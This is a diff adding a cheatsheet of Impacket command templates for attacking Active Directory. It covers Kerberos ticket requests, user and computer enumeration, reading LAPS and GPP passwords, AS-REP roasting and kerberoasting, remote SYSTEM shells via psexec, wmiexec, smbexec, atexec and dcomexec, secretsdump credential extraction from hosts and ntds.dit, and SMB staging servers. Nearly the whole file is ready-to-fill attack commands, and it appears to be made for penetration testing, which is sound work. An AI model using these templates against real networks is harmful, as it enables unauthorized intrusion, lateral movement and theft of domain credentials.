@@ -1,0 +1,117 @@
+% impacket
+@ vars-common
+
+; Auth patterns (work for almost every impacket script):
+;   password:  '<domain>/<user>:<password>@<ip>'
+;   NT hash:   -hashes ':<hash>' '<domain>/<user>@<ip>'
+;   AES key:   -aesKey <aes_key> '<domain>/<user>@<host_fqdn>'
+;   Kerberos:  export KRB5CCNAME=<ccache>; ... -k -no-pass '<domain>/<user>@<host_fqdn>'
+
+; ---- Kerberos tickets ----
+
+# impacket: request TGT with password
+getTGT.py '<domain>/<user>:<password>' -dc-ip <dc_ip>
+
+# impacket: request TGT with NT hash
+getTGT.py '<domain>/<user>' -hashes ':<hash>' -dc-ip <dc_ip>
+
+# impacket: use ccache ticket for following commands
+export KRB5CCNAME=<ccache>
+
+# impacket: inspect a ticket
+describeTicket.py <ccache>
+
+# impacket: convert kirbi <-> ccache
+ticketConverter.py <ticket_in> <ticket_out>
+
+# klist: show tickets in KRB5CCNAME
+klist
+
+; ---- Enumeration ----
+
+# impacket: list domain users
+GetADUsers.py -all -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: list domain computers
+GetADComputers.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: enumerate users/groups by SID (RID cycling)
+lookupsid.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: dump users via SAMR
+samrdump.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: find delegation settings
+findDelegation.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: read LAPS passwords you can read
+GetLAPSPassword.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: GPP passwords from SYSVOL
+Get-GPPPassword.py '<domain>/<user>:<password>@<dc_ip>'
+
+# impacket: read DACL of an object
+dacledit.py -action read -target '<target_user>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: read owner of an object
+owneredit.py -action read -target '<target_user>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: RPC endpoint dump
+rpcdump.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: NTLM info without creds
+DumpNTLMInfo.py <ip>
+
+# impacket: logged-on sessions / processes (Terminal Services)
+tstool.py '<domain>/<user>:<password>@<ip>' qwinsta
+
+; ---- Roasting ----
+
+# impacket: AS-REP roast from user list (no creds)
+GetNPUsers.py '<domain>/' -usersfile <users_file> -format hashcat -outputfile asrep.txt -dc-ip <dc_ip>
+
+# impacket: AS-REP roast all eligible users (authenticated)
+GetNPUsers.py '<domain>/<user>:<password>' -request -format hashcat -outputfile asrep.txt -dc-ip <dc_ip>
+
+# impacket: list SPN accounts (kerberoastable)
+GetUserSPNs.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# impacket: kerberoast all SPN accounts
+GetUserSPNs.py -request -dc-ip <dc_ip> -outputfile kerberoast.txt '<domain>/<user>:<password>'
+
+; ---- Remote access (admin) ----
+
+# impacket: psexec (SYSTEM shell via service)
+psexec.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: wmiexec (semi-interactive, runs as user)
+wmiexec.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: smbexec
+smbexec.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: atexec (single command via scheduled task)
+atexec.py '<domain>/<user>:<password>@<ip>' '<command>'
+
+# impacket: dcomexec
+dcomexec.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: SMB client
+smbclient.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: secretsdump remote (SAM/LSA, or NTDS on a DC)
+secretsdump.py '<domain>/<user>:<password>@<ip>'
+
+# impacket: secretsdump offline from saved hives
+secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# impacket: secretsdump offline from ntds.dit
+secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL -outputfile ntds-extract
+
+; ---- Servers ----
+
+# impacket: SMB server sharing current dir (SMB2, no auth)
+smbserver.py -smb2support share .
+
+# impacket: SMB server with credentials (newer Windows blocks guest)
+smbserver.py -smb2support -username '<user>' -password '<password>' share .
